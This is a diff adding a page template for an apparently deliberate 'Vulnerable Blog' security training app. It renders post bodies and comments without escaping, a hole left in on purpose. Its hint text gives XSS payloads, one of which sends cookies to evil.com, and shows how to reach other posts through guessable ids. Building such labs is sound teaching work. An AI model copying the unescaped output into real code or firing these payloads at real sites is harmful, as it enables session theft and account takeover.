@@ -1,0 +1,105 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title><%= post.title %> - Vulnerable Blog</title>
+    <link rel="stylesheet" href="/css/style.css">
+</head>
+<body>
+    <div class="container">
+        <header class="header">
+            <h1>Vulnerable Blog</h1>
+            <div class="user-info">
+                <a href="/dashboard" class="btn btn-small">Back to Dashboard</a>
+            </div>
+        </header>
+
+        <main class="main-content">
+            <article class="post-card">
+                <h1><%= post.title %></h1>
+                <div class="post-meta">
+                    By <a href="/profile/<%= post.username %>"><%= post.username %></a> 
+                    on <%= new Date(post.created_at).toLocaleDateString('ro-RO') %>
+                </div>
+                <div class="post-content">
+                    <%- post.content %>
+                </div>
+                <% if (currentUserId === post.user_id) { %>
+                    <div style="margin-top: 15px; display: flex; gap: 10px;">
+                        <a href="/posts/edit/<%= post.id %>" class="btn btn-small">Edit Post</a>
+                        <form action="/posts/delete/<%= post.id %>" method="POST" style="display: inline;" onsubmit="return confirm('Are you sure you want to delete this post?');">
+                            <button type="submit" class="btn btn-small" style="background: #dc3545;">Delete Post</button>
+                        </form>
+                    </div>
+                <% } %>
+            </article>
+
+            <section style="margin-top: 30px;">
+                <h2>Comments</h2>
+                
+                <form action="/comments/create" method="POST" style="margin-bottom: 20px;">
+                    <input type="hidden" name="post_id" value="<%= post.id %>">
+                    <div class="form-group">
+                        <label for="comment">Add a comment:</label>
+                        <textarea id="comment" name="comment" rows="3" style="width: 100%; padding: 10px; border: 1px solid #ddd; border-radius: 4px;" required></textarea>
+                    </div>
+                    <button type="submit" class="btn">Post Comment</button>
+                </form>
+
+                <% if (comments && comments.length > 0) { %>
+                    <div class="comments-list">
+                        <% comments.forEach(function(comment) { %>
+                            <div class="post-card" style="margin-bottom: 15px; padding: 15px;">
+                                <div class="post-meta">
+                                    <strong><%= comment.username %></strong> - <%= new Date(comment.created_at).toLocaleDateString('ro-RO') %>
+                                </div>
+                                <div style="margin-top: 5px;">
+                                    <%- comment.comment %>
+                                </div>
+                            </div>
+                        <% }); %>
+                    </div>
+                <% } else { %>
+                    <p style="color: #666;">No comments yet. Be the first to comment!</p>
+                <% } %>
+            </section>
+        </main>
+    </div>
+    
+    <% 
+    const pageName = 'View Post';
+    const hints = `
+        <div class="hint-section">
+            <h4>reflected xss in comments</h4>
+            <p>comments are displayed without sanitization.</p>
+            <p><strong>exploit - post a comment with javascript:</strong></p>
+            <pre>&lt;script&gt;alert('XSS in comment')&lt;/script&gt;
+&lt;img src=x onerror="document.location='http://evil.com?cookie='+document.cookie"&gt;</pre>
+            <p>this executes immediately when the page loads.</p>
+        </div>
+        
+        <div class="hint-section">
+            <h4>stored xss from post content</h4>
+            <p>if the post itself contains malicious scripts, they execute here too.</p>
+            <p>combined with comment xss, attackers can create multi-layered attacks.</p>
+        </div>
+        
+        <div class="hint-section">
+            <h4>insecure direct object reference (IDOR)</h4>
+            <p>post ids are sequential and predictable.</p>
+            <p><strong>exploit:</strong> change the url to access any post:</p>
+            <pre>/posts/view/1
+/posts/view/2
+/posts/view/999</pre>
+            <p>no authorization check for private posts.</p>
+        </div>
+        
+        <div class="hint-warning">
+            <strong>warning:</strong> xss can lead to session hijacking and account takeover.
+        </div>
+    `;
+    %>
+    <%- include('partials/hint-button', { pageName, hints }) %>
+</body>
+</html>
